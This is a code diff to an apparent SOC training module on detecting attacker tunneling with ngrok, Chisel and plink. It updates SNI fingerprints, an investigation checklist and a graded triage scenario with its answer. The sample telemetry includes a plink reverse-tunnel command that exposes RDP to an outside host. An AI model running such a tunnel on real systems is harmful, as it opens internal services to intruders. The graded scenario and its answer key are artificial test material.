@@ -42,7 +42,8 @@ const plinkReverseTunnelEvent: TelemetryEvent = {
     "winlog.event_data.ProcessId": 6120,
     "winlog.event_data.Image": "C:\\Users\\svc_report\\AppData\\Local\\Temp\\plink.exe",
     "winlog.event_data.Product": "PuTTY suite",
-    "winlog.event_data.Company": "PuTTY Project",
+    "winlog.event_data.Company": "Simon Tatham",
+    "winlog.event_data.Description": "Command-line SSH, Telnet, and Rlogin client",
     "winlog.event_data.OriginalFileName": "Plink",
     "winlog.event_data.CommandLine":
       "plink.exe -ssh -N -R 3389:127.0.0.1:3389 -P 443 -l relay -pw ******** 203.0.113.11",
@@ -402,7 +403,7 @@ const tunnelingRoom = {
       content:
         `Attackers increasingly favor legitimate, often digitally-signed, publicly-available tools over custom-built malware for exactly one reason: signature-based antivirus and simplistic allowlisting are far less likely to flag a well-known, legitimately-signed utility, and even when analysts do notice the tool running, its presence alone is genuinely ambiguous. Plenty of legitimate IT and developer workflows use these same tools.\n\n` +
         `**ngrok: instant public tunnels via a trusted SaaS provider**\n\n` +
-        `ngrok is a legitimate, widely-used developer tool that creates a public, internet-reachable HTTPS (or TCP) tunnel to a service running on a local/internal machine, entirely through ngrok's own cloud infrastructure: no port forwarding, no firewall changes, no public IP needed on the target's end at all. An attacker who has landed on an internal host can run the ngrok client to instantly expose an internal service (a web shell, an RDP session via a local proxy, a file share) to the public internet, or, in the other direction, establish an outbound tunnel back to infrastructure they control, entirely through what LOOKS like completely normal, legitimate SaaS traffic. The network fingerprint is distinctive once you know to look for it: TLS connections with an SNI matching ngrok's own domains (*.ngrok.io, *.ngrok-free.app, or a custom domain if the attacker has a paid ngrok plan), from a host that has no legitimate business reason to be reaching a consumer/developer tunneling SaaS product at all (a production database server, a domain controller, a finance file server) is a strong contextual anomaly, even though the traffic itself is genuinely encrypted, genuinely legitimate SaaS traffic from ngrok's own perspective.\n\n` +
+        `ngrok is a legitimate, widely-used developer tool that creates a public, internet-reachable HTTPS (or TCP) tunnel to a service running on a local/internal machine, entirely through ngrok's own cloud infrastructure: no port forwarding, no firewall changes, no public IP needed on the target's end at all. An attacker who has landed on an internal host can run the ngrok client to instantly expose an internal service (a web shell, an RDP session via a local proxy, a file share) to the public internet, or, in the other direction, establish an outbound tunnel back to infrastructure they control, entirely through what LOOKS like completely normal, legitimate SaaS traffic. The network fingerprint differs by side. A host running the ngrok agent keeps a long-lived TLS session to ngrok's agent service, SNI `connect.ngrok-agent.com` or a regional `connect.<region>.ngrok-agent.com` (agents older than 3.3 used `tunnel.<region>.ngrok.com`). A host that calls someone else's ngrok endpoint, for example an implant beaconing to C2 hidden behind ngrok, shows SNI on the endpoint domains such as `*.ngrok-free.app` or `*.ngrok.io` (or a custom domain on a paid plan). Either one from a host that has no legitimate business reason to be reaching a developer tunneling SaaS product at all (a production database server, a domain controller, a finance file server) is a strong contextual anomaly, even though the traffic itself is genuinely encrypted, genuinely legitimate SaaS traffic from ngrok's own perspective.\n\n` +
         `**Chisel: a fast, Go-based TCP/UDP tunnel, often for SOCKS pivoting**\n\n` +
         `Chisel is an open-source tool (also legitimately used by penetration testers and some IT teams) that creates a tunnel over HTTP, with the server and client both compiled as small, portable, single-file binaries, making it trivially easy to drop onto a compromised host with no installation and no dependencies. Chisel is very commonly paired specifically with SOCKS proxy functionality, letting an attacker stand up a full network pivot through a single dropped binary rather than needing SSH access (which requires valid credentials and an SSH server already running) at all. Its network fingerprint rides on HTTP/HTTPS, and while its default configuration has some recognizable characteristics (a specific banner/handshake behavior at the start of a session), operators increasingly customize these specifically to evade signature-based detection, which is exactly why behavioral signals (an unfamiliar, recently-dropped binary establishing a long-lived outbound connection with beacon-like or pivot-like traffic shape) matter more than static signatures for this tool specifically.\n\n` +
         `**plink.exe: PuTTY's command-line SSH client, and why EDR often trusts it by default**\n\n` +
@@ -416,8 +417,9 @@ const tunnelingRoom = {
         "-------------------------------------------------------\n" +
         "ngrok    Developers exposing a   Exfil/C2 tunnel via a\n" +
         "         local dev server for    trusted SaaS provider;\n" +
-        "         demos/webhooks          SNI = *.ngrok.io /\n" +
-        "                                 *.ngrok-free.app\n" +
+        "         demos/webhooks          SNI = connect.ngrok-agent.com\n" +
+        "                                 (agent) / *.ngrok-free.app\n" +
+        "                                 (endpoint)\n" +
         "\n" +
         "Chisel   Pentesters/some IT      Dropped single-file\n" +
         "         teams for authorized    binary, SOCKS pivot\n" +
@@ -492,7 +494,7 @@ const tunnelingRoom = {
         `**Step 3: Connection duration and byte pattern**\n\n` +
         `Is this a short, transactional connection (consistent with a normal request/response) or an unusually long-lived one (consistent with an interactive tunnel or pivot session kept open for hours)? Is the byte pattern symmetric/bursty (interactive shell activity) or beacon-shaped (small, consistent, regularly repeating)?\n\n` +
         `**Step 4: DNS and TLS metadata**\n\n` +
-        `If the connection is HTTPS, what does the SNI reveal (a known tunneling-SaaS domain like *.ngrok.io, an unfamiliar/self-signed-certificate destination)? What's the JA3/JA3S? Were there DNS queries immediately preceding this connection that themselves showed tunneling-statistical anomalies (high entropy, TXT-heavy, high query rate), sometimes the C2 channel itself IS the DNS traffic, rather than a separate follow-on TCP/TLS connection.\n\n` +
+        `If the connection is HTTPS, what does the SNI reveal (a known tunneling-SaaS domain like connect.ngrok-agent.com or *.ngrok-free.app, an unfamiliar/self-signed-certificate destination)? What's the TLS client and server fingerprint (JA4/JA4S where your sensors support it, JA3/JA3S otherwise)? Were there DNS queries immediately preceding this connection that themselves showed tunneling-statistical anomalies (high entropy, TXT-heavy, high query rate), sometimes the C2 channel itself IS the DNS traffic, rather than a separate follow-on TCP/TLS connection.\n\n` +
         `**Step 5: Correlate with everything else happening on that host and account**\n\n` +
         `Does this coincide with other suspicious activity: a recent phishing click, an unusual authentication event, a process that shouldn't be there, files recently dropped into an unusual directory (like Temp, as seen with plink.exe in this room's log analysis)? A single, isolated finding is weaker evidence than the same finding appearing alongside two or three other unrelated-looking anomalies on the same host in the same time window.\n\n` +
         `**Step 6: Check for a legitimate explanation BEFORE escalating (verify with the asset/change owner)**\n\n` +
@@ -510,7 +512,7 @@ const tunnelingRoom = {
         "  - short/transactional, long-lived interactive, or\n" +
         "      beacon-shaped (small, consistent, repeating)?\n" +
         "4. DNS + TLS metadata\n" +
-        "  - SNI, JA3/JA3S, preceding DNS anomalies\n" +
+        "  - SNI, JA4/JA4S (or JA3/JA3S), preceding DNS anomalies\n" +
         "5. Correlate with other activity on the same host/account\n" +
         "  - phishing click, odd auth event, dropped file, etc.\n" +
         "6. Check for a documented, legitimate explanation\n" +
@@ -677,7 +679,7 @@ const tunnelingRoom = {
       id: "tunnel-ac1",
       heading: "Verdict: An Engineer's Laptop Using ngrok During a Sprint Demo",
       scenario:
-        "A detection rule flagged WKS-DEV27, a software engineer's laptop, for establishing TLS sessions with SNI matching *.ngrok-free.app during business hours: the same tunneling service seen in the SRV-DB07 investigation. The record below is the proxy's web transaction. The SIEM adds what one record cannot show: a single session in the last hour, held open for 2,640 seconds, and the EDR join attributes it to ngrok.exe. Before deciding, review that and the context you gathered from IT and the change calendar, shown under the log.",
+        "A detection rule flagged WKS-DEV27, a software engineer's laptop, for establishing a TLS session with SNI connect.ngrok-agent.com, ngrok's agent service, during business hours: the same tunneling service seen in the SRV-DB07 investigation, this time from the agent side. The record below is the proxy's web transaction. The SIEM adds what one record cannot show: a single session in the last hour, held open for 2,640 seconds, and the EDR join attributes it to ngrok.exe. Before deciding, review that and the context you gathered from IT and the change calendar, shown under the log.",
       event: {
         id: "evt-tunnel-ac1-001",
         ts: "2026-07-02T14:30:00.000Z",
@@ -690,11 +692,11 @@ const tunnelingRoom = {
         dst_ip: "198.51.100.104",
         dst_port: 443,
         protocol: "tcp",
-        network: { domain: "c4a91f.ngrok-free.app" },
+        network: { domain: "connect.ngrok-agent.com" },
         it_verify_result: "confirmed",
         it_verify_message: "Standing exception on file since 2026-01: developer approved for ngrok use for stakeholder demos. Calendar shows a sprint demo at this exact time.",
         description:
-          "WKS-DEV27 established a TLS session with SNI c4a91f.ngrok-free.app during a scheduled sprint demo meeting; connection duration matches the meeting's scheduled length",
+          "WKS-DEV27's ngrok agent held a session to connect.ngrok-agent.com, publishing c4a91f.ngrok-free.app for the demo; connection duration matches the meeting's scheduled length",
         raw: {
           datetime: "Thu Jul 02 14:30:00 2026",
           reason: "Allowed",
@@ -713,15 +715,15 @@ const tunnelingRoom = {
           ClientIP: "10.40.6.155",
           status: "200",
           user: "d.ferreira@haldengeo.example",
-          url: "c4a91f.ngrok-free.app:443",
-          hostname: "c4a91f.ngrok-free.app",
+          url: "connect.ngrok-agent.com:443",
+          hostname: "connect.ngrok-agent.com",
           appname: "General Browsing",
           department: "Engineering",
         },
       },
       correct_verdict: "benign_true_positive",
       explanation:
-        "The ngrok SNI is the same as in Log Analysis 2, but the surrounding evidence differs on every axis that matters: the process is ngrok.exe (the developer's own tunneling client) on a developer laptop, not sqlservr.exe on a production database server; and it_verify_result confirms a standing, documented, six-month-old exception specifically authorizing this exact behavior for this exact user, the timing precisely matches a scheduled calendar event (a sprint demo, the documented legitimate use case), the connection count is a single session (not dozens of repeating beacon-shaped connections), and the duration (44 minutes) matches a plausible meeting length rather than an indefinitely-sustained tunnel. This is exactly the dual-use, legitimate case Reading 5 described. That makes this a benign true positive: the rule correctly caught a real ngrok tunnel, and the standing exception plus the calendar entry are the justification you cite when closing it. It is not a false positive, because nothing misfired, and that label would invite weakening the ngrok rule that also caught the real compromise on SRV-DB07.",
+        "This is the same tunneling service as Log Analysis 2, seen from the agent side, but the surrounding evidence differs on every axis that matters: the process is ngrok.exe (the developer's own tunneling client) on a developer laptop, not sqlservr.exe on a production database server; and it_verify_result confirms a standing, documented, six-month-old exception specifically authorizing this exact behavior for this exact user, the timing precisely matches a scheduled calendar event (a sprint demo, the documented legitimate use case), the connection count is a single session (not dozens of repeating beacon-shaped connections), and the duration (44 minutes) matches a plausible meeting length rather than an indefinitely-sustained tunnel. This is exactly the dual-use, legitimate case Reading 5 described. That makes this a benign true positive: the rule correctly caught a real ngrok tunnel, and the standing exception plus the calendar entry are the justification you cite when closing it. It is not a false positive, because nothing misfired, and that label would invite weakening the ngrok rule that also caught the real compromise on SRV-DB07.",
       fp_trap:
         "After Log Analysis 2's finding that an ngrok connection from a database server was a serious active compromise, it's tempting to treat ANY ngrok traffic as inherently high-severity from now on. But the room was explicit throughout: the tool's presence alone is never sufficient; context is everything. Here, unlike the database server case, there IS a documented business justification, an authorized user with a standing exception, a single (not repeating/beacon-shaped) session, and calendar corroboration, none of which existed in the malicious example. Escalating this identically to the database server finding, purely because both involve the string 'ngrok', would ignore every contextual differentiator this room has spent six readings teaching you to weigh.",
       xp: 30,
